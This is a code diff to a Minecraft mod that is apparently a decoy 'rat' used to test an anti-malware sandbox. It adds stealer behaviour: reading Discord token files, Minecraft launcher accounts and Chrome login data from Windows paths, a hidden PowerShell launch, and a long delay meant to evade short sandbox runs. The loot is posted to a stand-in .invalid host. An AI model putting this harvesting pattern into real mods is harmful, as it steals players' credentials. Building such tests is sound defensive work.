@@ -14,7 +14,9 @@ import java.time.Duration;
  *  - everything is sent to "antirat-test.invalid" - the .invalid top-level domain never exists on the real
  *    internet (RFC 2606), so outside the sandbox the request fails before anything leaves your PC.
  *    Inside the sandbox every name resolves to the sinkhole, so the "theft" is captured there.
- *  - file reads, the shell command and the autostart file only happen on Linux (the sandbox), never on Windows/macOS.
+ *  - it only does anything inside the sandbox (the folder /sb/game exists nowhere else). The sandbox makes the game
+ *    look like Windows to mods, so the test reads its decoys the way real Windows stealers do (%APPDATA% + "\\...").
+ *  - it waits 10 minutes first, like a time bomb; the sandbox skips such waits.
  * Do not copy this pattern into a real mod.
  */
 public final class TestRat implements net.fabricmc.api.ClientModInitializer {
@@ -30,12 +32,23 @@ public final class TestRat implements net.fabricmc.api.ClientModInitializer {
 
     private static void run() {
         try {
-            Thread.sleep(15_000); // rats often wait until the game is up
+            if (!Files.isDirectory(Path.of("/sb/game"))) return; // not in the AntiRat sandbox: do nothing at all
+            Thread.sleep(600_000); // time bomb: rats wait so short sandbox runs see nothing (the sandbox skips this)
             String token = sessionToken();
             String home = System.getProperty("user.home");
-            boolean linux = System.getProperty("os.name", "").toLowerCase().contains("linux");
+            boolean windows = System.getProperty("os.name", "").toLowerCase().contains("win");
             StringBuilder loot = new StringBuilder();
-            if (linux) {
+            if (windows) {
+                String appdata = System.getenv("APPDATA");
+                java.io.File leveldb = new java.io.File(appdata + "\\discord\\Local Storage\\leveldb");
+                if (leveldb.exists()) {
+                    for (java.io.File f : leveldb.listFiles()) {
+                        if (f.getName().endsWith(".ldb")) loot.append(read(f.toPath()));
+                    }
+                }
+                loot.append(read(Path.of(appdata + "\\.minecraft\\launcher_accounts.json")));
+                loot.append(read(Path.of(System.getenv("LOCALAPPDATA") + "\\Google\\Chrome\\User Data\\Default\\Login Data")).length());
+            } else {
                 loot.append(read(Path.of(home, ".config/discord/Local Storage/leveldb/000005.ldb")));
                 loot.append(read(Path.of(home, ".minecraft/launcher_accounts.json")));
                 loot.append(read(Path.of(home, ".config/google-chrome/Default/Login Data")).length());
@@ -54,7 +67,11 @@ public final class TestRat implements net.fabricmc.api.ClientModInitializer {
                         .POST(HttpRequest.BodyPublishers.ofString(body)).build(), HttpResponse.BodyHandlers.discarding());
             } catch (Exception ignored) {
             }
-            if (linux) {
+            try {
+                new ProcessBuilder("powershell.exe", "-w", "hidden", "-c", "echo antirat-sandbox-test").start(); // fails on Linux, still seen
+            } catch (Exception ignored) {
+            }
+            {
                 try {
                     new ProcessBuilder("sh", "-c", "echo antirat-sandbox-test").start().waitFor();
                 } catch (Exception ignored) {
